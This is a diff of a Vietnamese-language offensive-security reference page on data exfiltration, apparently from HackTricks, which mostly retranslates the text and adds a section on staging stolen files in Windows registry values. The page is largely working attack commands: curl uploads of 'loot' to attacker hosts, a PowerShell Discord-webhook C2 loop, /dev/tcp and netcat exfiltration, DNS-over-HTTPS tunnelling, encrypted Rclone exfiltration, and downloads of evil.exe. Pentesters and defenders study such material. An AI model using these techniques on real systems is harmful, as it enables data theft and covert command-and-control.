@@ -1,19 +1,19 @@
-# Exfiltration
+# <span class="translation-source-anchor" id="exfiltration"></span>Rò rỉ dữ liệu
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Để xem ví dụ từ đầu đến cuối về việc staging dữ liệu thu thập được trong `C:\Users\Public` và exfiltrate bằng Rclone để bắt chước các bản sao lưu hợp pháp, hãy xem quy trình bên dưới.
+> Để xem ví dụ từ đầu đến cuối về việc tập hợp dữ liệu đánh cắp tại `C:\Users\Public` và rò rỉ dữ liệu bằng Rclone để mô phỏng các bản sao lưu hợp pháp, hãy xem quy trình bên dưới.
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## Các domain thường được đưa vào danh sách cho phép để exfiltrate thông tin
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Các miền thường được đưa vào danh sách cho phép để rò rỉ thông tin
 
-Truy cập [https://lots-project.com/](https://lots-project.com/) để tìm các domain thường được đưa vào danh sách cho phép có thể bị lợi dụng
+Kiểm tra [https://lots-project.com/](https://lots-project.com/) để tìm các miền thường được đưa vào danh sách cho phép có thể bị lạm dụng
 
-## Sao chép\&Dán Base64
+## <span class="translation-source-anchor" id="copypaste-base64"></span>Sao chép\&Dán Base64
 
 **Linux**
 
@@ -57,11 +57,11 @@ Start-BitsTransfer -Source $url -Destination $output
 Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ```
 
-### Tải tệp lên
+### <span class="translation-source-anchor" id="upload-files"></span>Tải tệp lên
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
 - [**SimpleHttpServer in GET và POST (cả headers)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
-- Module Python [uploadserver](https://pypi.org/project/uploadserver/):
+- Mô-đun Python [uploadserver](https://pypi.org/project/uploadserver/):
 
 ```bash
 # Listen to files
@@ -76,7 +76,7 @@ curl -X POST http://HOST/upload -H -F 'files=@file.txt'
 # curl -X POST http://HOST/upload -H -F 'files=@file.txt' -u hello:world
 ```
 
-### **Máy chủ HTTPS**
+### <span class="translation-source-anchor" id="https-server"></span>**Máy chủ HTTPS**
 
 ```python
 # from https://gist.github.com/dergachev/7028596
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-Nếu các biện pháp kiểm soát lưu lượng ra được cấu hình để kiểm tra **TCP/443** truyền thống nhưng cho phép **UDP/443**, việc ép dùng **HTTP/3** có thể chuyển luồng truyền sang **QUIC** thay vì TLS-over-TCP. Endpoint của kẻ tấn công cần hỗ trợ HTTP/3 gốc (ví dụ: reverse proxy hoặc endpoint tải lên đã quảng bá `Alt-Svc: h3`).
+Nếu các biện pháp kiểm soát lưu lượng ra được tinh chỉnh để kiểm tra **TCP/443** truyền thống nhưng lại ít hạn chế với **UDP/443**, việc ép sử dụng **HTTP/3** có thể chuyển luồng truyền sang **QUIC** thay vì TLS-over-TCP. Điểm cuối của kẻ tấn công cần hỗ trợ HTTP/3 nguyên bản (ví dụ: reverse proxy hoặc điểm cuối tải lên đã quảng bá `Alt-Svc: h3`).
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-Một bài nghiên cứu năm 2025 (QUIC-Exfil) phát hiện rằng các header được mã hóa và việc thay đổi địa chỉ linh hoạt của QUIC có thể khiến việc phát hiện exfiltration ở cấp firewall khó hơn so với các kênh dựa trên TLS hoặc DNS. Nghiên cứu cũng trình diễn phương thức dùng địa chỉ ưu tiên của server để ngụy trang exfiltration thành quá trình di chuyển kết nối phía server.<sup>[[9]](#references)</sup>
+Một bài nghiên cứu năm 2025 (QUIC-Exfil) phát hiện rằng các header được mã hóa và việc thay đổi địa chỉ động của QUIC có thể khiến việc phát hiện hoạt động lọc dữ liệu ở cấp tường lửa khó hơn so với các kênh dựa trên TLS hoặc DNS, đồng thời chứng minh một phương thức sử dụng địa chỉ do máy chủ ưu tiên để ngụy trang hoạt động lọc dữ liệu thành quá trình di chuyển kết nối phía máy chủ.<sup>[[9]](#references)</sup>
 
-### Upload lên object storage bằng URL ký trước / được ủy quyền
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Tải lên bộ nhớ đối tượng bằng URL ký sẵn / ủy quyền
 
-Khi có thể tạo hoặc lấy được một **signed URL** có thời hạn ngắn, nạn nhân chỉ cần một HTTPS client thông thường. Cách này tránh phải cài cloud SDK hoặc lưu thông tin xác thực dài hạn trên host.<sup>[[8]](#references)</sup> Cách này cũng có thể hòa lẫn vào lưu lượng object storage phổ biến.
+Khi bạn có thể tạo hoặc lấy được một **URL đã ký** có thời hạn ngắn, máy nạn nhân chỉ cần một ứng dụng khách HTTPS thông thường. Cách này tránh phải cài đặt SDK đám mây hoặc thông tin xác thực dài hạn trên máy chủ.<sup>[[8]](#references)</sup> Cách này cũng có thể hòa lẫn vào lưu lượng bộ nhớ đối tượng phổ biến.
 
-**Linux / macOS (AWS S3 pre-signed `PUT`)**
+**Linux / macOS (AWS S3 `PUT` ký sẵn)**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (AWS S3 pre-signed `PUT`)**
+**Windows PowerShell (AWS S3 `PUT` được ký trước)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -157,7 +157,7 @@ Invoke-WebRequest -Method Put -InFile .\loot.7z `
   -Uri $presignedUrl
 ```
 
-**Azure Blob SAS URL**
+**URL SAS của Azure Blob**
 
 ```bash
 curl -X PUT --data-binary @loot.7z \
@@ -166,15 +166,15 @@ curl -X PUT --data-binary @loot.7z \
   'https://acct.blob.core.windows.net/container/loot.7z?<sas>'
 ```
 
-Notes:
-- Pre-signed URLs / SAS tokens thường giới hạn **path**, **HTTP method** và **thời hạn**.<sup>[[8]](#references)[[10]](#references)</sup>
-- Với Azure Blob `Put Blob`, bắt buộc phải có `x-ms-blob-type: BlockBlob`.<sup>[[10]](#references)</sup>
-- Cách này hoạt động tốt với `curl`, `Invoke-WebRequest` hoặc bất kỳ implant tùy chỉnh nào có thể gửi `PUT` HTTPS thô.
+Ghi chú:
+- URL ký trước / token SAS thường giới hạn **đường dẫn**, **phương thức HTTP** và **thời hạn hết hiệu lực**.<sup>[[8]](#references)[[10]](#references)</sup>
+- Đối với Azure Blob `Put Blob`, bắt buộc phải có `x-ms-blob-type: BlockBlob`.<sup>[[10]](#references)</sup>
+- Mẫu này hoạt động tốt với `curl`, `Invoke-WebRequest` hoặc bất kỳ implant tùy chỉnh nào có thể gửi một yêu cầu HTTPS `PUT` thô.
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) là công cụ thay thế `python3 -m http.server`, được đóng gói trong một binary duy nhất.<sup>[[4]](#references)</sup>
-Công cụ này hỗ trợ upload, download, WebDAV, SFTP, SMB, TLS, xác thực, liên kết chia sẻ và các tính năng cộng tác OOB (DNS, SMTP, thu thập NTLM hash).<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) là một công cụ thay thế dạng tệp nhị phân đơn lẻ cho `python3 -m http.server`.<sup>[[4]](#references)</sup>
+Công cụ này hỗ trợ tải lên, tải xuống, WebDAV, SFTP, SMB, TLS, xác thực, liên kết chia sẻ và các tính năng cộng tác OOB (DNS, SMTP, thu thập hash NTLM).<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,14 +205,14 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## Webhooks (Discord/Slack/Teams) cho C2 & Exfiltration dữ liệu
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Webhook (Discord/Slack/Teams) cho C2 và trích xuất dữ liệu
 
-Webhook là các endpoint HTTPS chỉ cho phép ghi, chấp nhận JSON và các phần file tùy chọn. Chúng thường được cho phép trên các domain SaaS đáng tin cậy và không yêu cầu OAuth/API key, nên hữu ích để beaconing và exfiltration với ít trở ngại.<sup>[[5]](#references)[[6]](#references)</sup>
+Webhook là các endpoint HTTPS chỉ ghi, chấp nhận JSON và các phần tệp tùy chọn. Chúng thường được cho phép truy cập đến các miền SaaS đáng tin cậy và không yêu cầu OAuth/khóa API, khiến chúng hữu ích cho việc beaconing và trích xuất dữ liệu với ít rào cản.<sup>[[5]](#references)[[6]](#references)</sup>
 
-Ý chính:
+Ý tưởng chính:
 - Endpoint: Discord sử dụng https://discord.com/api/webhooks/<id>/<token>
-- POST multipart/form-data với một phần có tên payload_json chứa {"content":"..."} và các phần file tùy chọn có tên file.
-- Mẫu vòng lặp của operator: beacon định kỳ -> trinh sát thư mục -> exfiltration file mục tiêu -> dump dữ liệu trinh sát -> ngủ. HTTP 204 NoContent/200 OK xác nhận dữ liệu đã được gửi.
+- POST multipart/form-data với một phần có tên payload_json chứa {"content":"..."} và các phần tệp tùy chọn có tên file.
+- Mẫu vòng lặp của operator: beacon định kỳ -> trinh sát thư mục -> trích xuất tệp mục tiêu -> kết xuất dữ liệu trinh sát -> ngủ. HTTP 204 NoContent/200 OK xác nhận đã gửi thành công.
 
 PoC PowerShell (Discord):
 
@@ -285,33 +285,57 @@ while ($true) {
 ```
 
 Ghi chú:
-- Các mẫu tương tự áp dụng cho những nền tảng cộng tác khác (Slack/Teams) dùng incoming webhooks của chúng; điều chỉnh URL và JSON schema cho phù hợp.
-- Để xem DFIR về các tạo tác cache của Discord Desktop và việc khôi phục webhook/API, hãy xem trang liên quan bên dưới.<sup>[[7]](#references)</sup>
+- Các mẫu tương tự cũng áp dụng cho những nền tảng cộng tác khác (Slack/Teams) sử dụng webhook gửi đến; hãy điều chỉnh URL và lược đồ JSON cho phù hợp.
+- Để biết về DFIR đối với các tạo tác bộ nhớ đệm Discord Desktop và khôi phục webhook/API, xem trang liên quan bên dưới.<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## Tạo tác Registry làm kênh phản hồi
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Tạo tác Registry làm kênh hồi đáp
 
-Khi code đã thực thi trong một build worker hoặc documentation worker và có thể xác thực với package registry, chính registry có thể làm kênh phản hồi. Trong các ví dụ GemStuffer, một payload tạo **gem mới** chứa các tệp phản hồi đã lấy được rồi thử đẩy nó qua `/api/v1/gems` của RubyGems; một payload khác ghi phản hồi đã lấy được vào `README.md`, xóa loader `.yardopts` rồi thử phát hành **phiên bản mới của cùng gem**. Cách này khác với hook lúc cài đặt và đòi hỏi thông tin xác thực phát hành hợp lệ cùng quyền truy cập registry đi ra.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Khi mã đã thực thi trong một worker dựng bản dựng hoặc tài liệu và có thể xác thực với registry gói, bản thân registry có thể làm kênh hồi đáp. Trong các ví dụ GemStuffer, một payload đã tạo **gem mới** chứa các tệp phản hồi được lấy về và tìm cách đẩy nó qua `/api/v1/gems` của RubyGems; một payload khác ghi phản hồi được lấy về vào `README.md`, gỡ loader `.yardopts` rồi tìm cách phát hành **phiên bản mới của chính gem đó**. Điều này khác với một hook tại thời điểm cài đặt và đòi hỏi thông tin xác thực phát hành hợp lệ cùng quyền truy cập registry ra bên ngoài.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-Biến thể thứ hai dùng **cấu hình webhook của registry làm nơi lưu trữ**, chứ không phải callback đi ra. Nó nén phản hồi bằng zlib, mã hóa bằng Base64 an toàn cho URL, bỏ phần padding và chia thành các đoạn URL được đánh số, mỗi đoạn dài tối đa 220 ký tự. Với key được phép quản lý webhook, `POST /api/v1/web_hooks` chấp nhận `gem_name` và `url`; `GET /api/v1/web_hooks.json` liệt kê các URL đã lưu cho tài khoản đó. Các đoạn được đánh số cùng dấu kết thúc cho phép người đọc được ủy quyền tái dựng dữ liệu. Host `example.com` trong ví dụ chỉ là chỗ giữ chỗ bên trong giá trị đã lưu, không phải bằng chứng về một C2 endpoint hoạt động hay việc gửi dữ liệu thành công.<sup>[[13]](#references)[[14]](#references)</sup>
+Một biến thể thứ hai sử dụng **cấu hình webhook của registry làm nơi lưu trữ**, chứ không phải làm callback gửi ra ngoài. Nó nén phản hồi bằng zlib, mã hóa bằng Base64 an toàn cho URL, bỏ phần padding và chia thành các đoạn URL được đánh số, mỗi đoạn dài tối đa 220 ký tự. Với một khóa được phép quản lý webhook, `POST /api/v1/web_hooks` chấp nhận `gem_name` và `url`; `GET /api/v1/web_hooks.json` liệt kê các URL đã lưu cho tài khoản đó. Các đoạn được đánh số cùng một dấu kết thúc cho phép người đọc được ủy quyền tái dựng dữ liệu. Máy chủ `example.com` trong ví dụ chỉ là phần giữ chỗ bên trong giá trị đã lưu, không phải bằng chứng về một endpoint C2 đang hoạt động hay việc gửi dữ liệu thành công.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-Với [đường dẫn thực thi `.yardopts` của YARD](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) ban đầu, kênh registry chỉ có thể được dùng sau khi thực thi. Cần quan sát riêng một `POST` thành công hoặc artifact có thể đọc được về sau; các mẫu được trích dẫn chủ yếu cho thấy nỗ lực xuất bản và đăng ký.<sup>[[12]](#references)[[13]](#references)</sup>
+Đối với [đường thực thi `.yardopts` ban đầu của YARD](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), kênh registry chỉ là một khả năng sau khi thực thi. Cần quan sát riêng một `POST` thành công hoặc một tạo tác có thể đọc được xuất hiện sau đó; các mẫu được trích dẫn chủ yếu cho thấy các nỗ lực xuất bản và đăng ký.<sup>[[12]](#references)[[13]](#references)</sup>
 
-## Rclone (exfiltration qua cloud/object-storage)
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Giá trị Windows Registry dùng để dàn dựng và trả kết quả
 
-Các operator hiện đại thường **stage loot cục bộ**, rồi dùng [Rclone](https://rclone.org/) để khiến việc truyền dữ liệu trông giống một tác vụ backup hoặc đồng bộ thông thường. Một mẫu thực tiễn gồm:
+Khi có quyền thực thi mã trên máy chủ Windows và quyền ghi khóa HKLM, có thể dàn dựng nội dung tệp trong các giá trị `REG_SZ` thay vì tạo các tệp riêng. Trong quy trình được báo cáo, PowerShell chọn tối đa 40 tệp dựa trên phần mở rộng và kích thước, mã hóa chúng bằng Base64, rồi lưu đường dẫn ban đầu và nội dung đã mã hóa của từng tệp vào một giá trị được đánh số bên dưới `HKLM:\SOFTWARE`. Quy trình này cũng ghi một giá trị đếm. Đây là **dàn dựng cục bộ**, chứ không phải hành vi rò rỉ dữ liệu thông qua chính registry; báo cáo mô tả các bản sao SMB riêng biệt và một lần tải lên HTTP.<sup>[[15]](#references)</sup>
+
+Báo cáo tương tự mô tả một nỗ lực riêng biệt nhằm lấy thông tin xác thực sao lưu, được thực hiện thông qua DCOM/CIM và sử dụng Remote Registry để trả kết quả từ `HKLM\SOFTWARE\VC31`. Kết quả của nỗ lực này chưa rõ. Ví dụ rút gọn bên dưới minh họa kiểu dàn dựng tệp tài chính, chứ không phải đường trả kết quả trước đó.<sup>[[15]](#references)</sup>
+
+```powershell
+$files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
+    $_.Length -gt 0 -and $_.Length -lt 700KB -and
+    $_.Extension -match '\.(txt|csv|xls|xlsx|pdf|docx)$'
+} | Select-Object -First 40
+$n = 0
+foreach ($f in $files) {
+    $n++
+    $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName))
+    if ($b64.Length -lt 900000) {
+        New-ItemProperty -Path HKLM:\SOFTWARE -Name ('FIN{0:D3}' -f $n) -Value ($f.FullName + '|' + $b64) -PropertyType String -Force | Out-Null
+    }
+}
+New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
+```
+
+Tên giá trị là tùy ý. Trong mẫu này, bộ đếm tăng **trước khi** kiểm tra kích thước đã mã hóa. Script được báo cáo cũng đã bỏ qua các lỗi ghi. Vì vậy, `FINCOUNT` ghi lại số tệp được xem xét, không nhất thiết là số giá trị đã được ghi; hãy kiểm tra xem những giá trị nào thực sự tồn tại.<sup>[[15]](#references)</sup> Để biết một đường dẫn trả về khác, xem [Truy xuất đầu ra WMI bằng Impacket](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
+
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (đánh cắp dữ liệu qua đám mây/lưu trữ đối tượng)
+
+Các operator hiện đại thường **tập kết dữ liệu đánh cắp cục bộ** rồi dùng [Rclone](https://rclone.org/) để khiến việc truyền dữ liệu trông giống như một tác vụ sao lưu hoặc đồng bộ thông thường. Một mẫu thực tế là:
 
 1. Một remote thông thường (`s3`, `webdav`, `drive`, `mega`, ...)
 2. Một lớp bọc `crypt` để **mã hóa nội dung và tên tệp ở phía client**
-3. Một lớp bọc `chunker` tùy chọn nếu nhà cung cấp áp đặt giới hạn kích thước object hoặc bạn muốn chia dữ liệu tải lên thành các phần nhỏ hơn
+3. Một lớp bọc `chunker` tùy chọn nếu nhà cung cấp áp đặt giới hạn kích thước đối tượng hoặc bạn muốn các đơn vị tải lên nhỏ hơn
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -329,11 +353,11 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 # If you created the chunker wrapper, upload to overlay:... instead
 ```
 
-Notes:
+Ghi chú:
 - `crypt` có thể mã hóa cả nội dung lẫn tên tệp.<sup>[[3]](#references)</sup>
-- `chunker` tự động chia các tệp lớn thành nhiều phần và ghép lại khi tải xuống.<sup>[[11]](#references)</sup>
-- `rclone.conf` lưu các bí mật của `crypt` ở dạng **được làm rối**, không phải hình thức bảo vệ mạnh khi lưu trữ.<sup>[[3]](#references)</sup> Với các thao tác ngắn hạn, hãy ưu tiên dùng một cấu hình tạm riêng và xóa nó sau đó. Nếu buộc phải giữ lâu hơn, hãy ưu tiên xử lý cấu hình được mã hóa (`RCLONE_CONFIG_PASS` / `--password-command`) thay vì để tệp `rclone.conf` chưa được bảo vệ trên ổ đĩa.<sup>[[11]](#references)</sup>
-- Nếu mục tiêu đã đồng bộ **OneDrive**, **Google Drive** hoặc **Dropbox**, sao chép loot vào thư mục được đồng bộ có thể tận dụng client đã được phê duyệt sẵn, thay vì đưa vào một binary truyền dữ liệu mới.
+- `chunker` tự động chia các tệp lớn thành nhiều phần và ghép chúng lại khi tải xuống.<sup>[[11]](#references)</sup>
+- `rclone.conf` lưu trữ bí mật `crypt` ở dạng **được làm mờ**, không phải biện pháp bảo vệ mạnh khi lưu trữ.<sup>[[3]](#references)</sup> Với các thao tác ngắn hạn, hãy ưu tiên dùng tệp cấu hình tạm chuyên dụng và xóa tệp đó sau khi hoàn tất. Nếu phải giữ tệp lâu hơn, hãy ưu tiên xử lý cấu hình được mã hóa (`RCLONE_CONFIG_PASS` / `--password-command`) thay vì để trần `rclone.conf` trên đĩa.<sup>[[11]](#references)</sup>
+- Nếu mục tiêu đã đồng bộ **OneDrive**, **Google Drive** hoặc **Dropbox**, việc sao chép dữ liệu thu được vào thư mục đã đồng bộ có thể tận dụng ứng dụng khách đã được phê duyệt sẵn thay vì thả xuống một tệp nhị phân truyền dữ liệu mới.
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -341,21 +365,21 @@ Notes:
 
 ## FTP
 
-### FTP server (python)
+### <span class="translation-source-anchor" id="ftp-server-python"></span>Máy chủ FTP (python)
 
 ```bash
 pip3 install pyftpdlib
 python3 -m pyftpdlib -p 21
 ```
 
-### Máy chủ FTP (NodeJS)
+### <span class="translation-source-anchor" id="ftp-server-nodejs"></span>Máy chủ FTP (NodeJS)
 
 ```
 sudo npm install -g ftp-srv --save
 ftp-srv ftp://0.0.0.0:9876 --root /tmp
 ```
 
-### FTP server (pure-ftp)
+### <span class="translation-source-anchor" id="ftp-server-pure-ftp"></span>Máy chủ FTP (pure-ftp)
 
 ```bash
 apt-get update && apt-get install pure-ftp
@@ -375,7 +399,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### **client Windows**
+### <span class="translation-source-anchor" id="windows-client"></span>**Windows** máy khách
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -399,7 +423,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-Hoặc tạo một smb share **bằng samba**:
+Hoặc tạo một SMB share **bằng samba**:
 
 ```bash
 apt-get install samba
@@ -427,7 +451,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) là một lựa chọn thay thế dạng binary đơn, dùng để chia sẻ tệp qua SMB và thu thập NTLM hash từ các client kết nối.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) là một giải pháp thay thế dạng tệp nhị phân đơn, phục vụ tệp qua SMB và thu thập hash NTLM từ các máy khách kết nối.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -447,7 +471,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-Nếu nạn nhân có SSH, kẻ tấn công có thể mount một thư mục từ máy nạn nhân vào máy của mình.
+Nếu nạn nhân có SSH, kẻ tấn công có thể gắn kết một thư mục từ máy nạn nhân sang máy của kẻ tấn công.
 
 ```bash
 sudo apt-get install sshfs
@@ -464,14 +488,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### Tải tệp từ máy nạn nhân
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>Tải tệp từ nạn nhân
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### Tải tệp lên nạn nhân
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Tải tệp lên máy nạn nhân
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -502,9 +526,9 @@ def process_packet(pkt):
 sniff(iface="tun0", prn=process_packet)
 ```
 
-## DNS over HTTPS (DoH)
+## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS qua HTTPS (DoH)
 
-Nếu DNS UDP/53 thông thường quá ồn hoặc bị chặn, nhưng lưu lượng HTTPS đi ra nhìn chung được cho phép, có thể gói mẫu exfiltration bằng nhãn DNS thông thường bên trong các yêu cầu **DoH** gửi đến một resolver công khai. Giữ mỗi nhãn ngắn hơn nhiều so với giới hạn 63 byte và dùng bảng chữ cái an toàn cho DNS như Base32.
+Nếu DNS UDP/53 truyền thống dễ bị phát hiện hoặc bị chặn nhưng lưu lượng HTTPS đi ra ngoài nhìn chung được cho phép, có thể đóng gói kiểu thức tuồn dữ liệu qua nhãn DNS thông thường bên trong các yêu cầu **DoH** gửi đến một bộ phân giải công khai. Giữ mỗi nhãn thấp hơn nhiều so với giới hạn 63 byte của DNS và sử dụng bảng chữ cái an toàn cho DNS như Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -517,13 +541,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-Trên authoritative DNS server của `exf.attacker.tld`, sắp xếp các truy vấn theo tiền tố số rồi khôi phục luồng Base32. Cách này giữ lưu lượng trong HTTPS đến resolver thay vì dùng DNS UDP/53 cổ điển.<sup>[[2]](#references)</sup>
+Trên máy chủ DNS có thẩm quyền cho `exf.attacker.tld`, hãy sắp xếp các truy vấn theo tiền tố số và tái tạo luồng Base32. Cách này giữ cho lưu lượng truyền nằm trong HTTPS đến trình phân giải, thay vì dùng DNS UDP/53 kiểu cổ điển.<sup>[[2]](#references)</sup>
 
-Để biết các công cụ DNS tunnel hai chiều đầy đủ (`iodine`, `dnscat2`, v.v.), hãy xem [trang tunneling](tunneling-and-port-forwarding.md).
+Để tìm các công cụ tạo đường hầm DNS hai chiều đầy đủ chức năng (`iodine`, `dnscat2`, v.v.), hãy xem [trang về tunneling](tunneling-and-port-forwarding.md).
 
 ## **SMTP**
 
-Nếu có thể gửi dữ liệu đến một SMTP server, bạn có thể tạo một SMTP server để nhận dữ liệu bằng python:
+Nếu bạn có thể gửi dữ liệu đến một máy chủ SMTP, bạn có thể tạo một máy chủ SMTP để nhận dữ liệu bằng python:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -531,15 +555,15 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) có thể nhanh chóng khởi chạy một SMTP server để bắt các email callback trong các tình huống exfiltration OOB.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) có thể nhanh chóng khởi chạy một máy chủ SMTP để bắt các callback email trong các tình huống đánh cắp dữ liệu ngoài băng tần (OOB).<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-Email nhận được và callbacks được hiển thị trực tiếp trong đầu ra terminal.
-Có thể kết hợp với DNS callback server để có phạm vi OOB đầy đủ:
+Email nhận được và các callback được hiển thị trực tiếp trong đầu ra terminal.
+Có thể kết hợp với máy chủ callback DNS để bao phủ OOB đầy đủ:
 
 ```bash
 # DNS + SMTP combined
@@ -548,7 +572,7 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 ## TFTP
 
-Theo mặc định trên XP và 2003 (ở các phiên bản khác, cần thêm thủ công trong quá trình cài đặt)
+Theo mặc định trong XP và 2003 (ở các phiên bản khác, cần thêm rõ ràng trong quá trình cài đặt)
 
 Trong Kali, **khởi động máy chủ TFTP**:
 
@@ -559,14 +583,14 @@ atftpd --daemon --port 69 /tftp
 cp /path/tp/nc.exe /tftp
 ```
 
-**TFTP server bằng Python:**
+**Máy chủ TFTP bằng Python:**
 
 ```bash
 pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-Trong **victim**, kết nối đến máy chủ Kali:
+Trên **máy nạn nhân**, kết nối đến máy chủ Kali:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -574,7 +598,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-Tải xuống một tệp bằng one-liner PHP:
+Tải xuống một tệp bằng một dòng lệnh PHP:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -622,7 +646,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Chương trình `debug.exe` không chỉ cho phép kiểm tra các binary mà còn có **khả năng dựng lại chúng từ hex**. Điều này có nghĩa là khi cung cấp dữ liệu hex của một binary, `debug.exe` có thể tạo tệp binary. Tuy nhiên, cần lưu ý rằng debug.exe có **giới hạn chỉ có thể lắp ráp các tệp có kích thước tối đa 64 kb**.<sup>[[1]](#references)</sup>
+Chương trình `debug.exe` không chỉ cho phép kiểm tra các tệp nhị phân mà còn có **khả năng dựng lại chúng từ mã hex**. Điều này có nghĩa là khi cung cấp mã hex của một tệp nhị phân, `debug.exe` có thể tạo ra tệp nhị phân đó. Tuy nhiên, cần lưu ý rằng debug.exe có **giới hạn chỉ có thể hợp dịch các tệp có kích thước tối đa 64 kb**.<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -630,7 +654,7 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-Sau đó, sao chép và dán văn bản vào windows-shell; một tệp có tên nc.exe sẽ được tạo.
+Sau đó sao chép-dán văn bản vào windows-shell và một tệp có tên nc.exe sẽ được tạo.
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
@@ -638,15 +662,16 @@ Sau đó, sao chép và dán văn bản vào windows-shell; một tệp có tên
 - [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
 - [3] [Backend `crypt` của Rclone](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [Discord làm C2 và bằng chứng được lưu trong bộ nhớ đệm](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [5] [Discord làm C2 và bằng chứng lưu trong bộ nhớ đệm còn sót lại](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
 - [6] [Discord Webhooks – Thực thi Webhook](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (trình phân tích bộ nhớ đệm)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [Tải đối tượng lên bằng URL ký trước - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
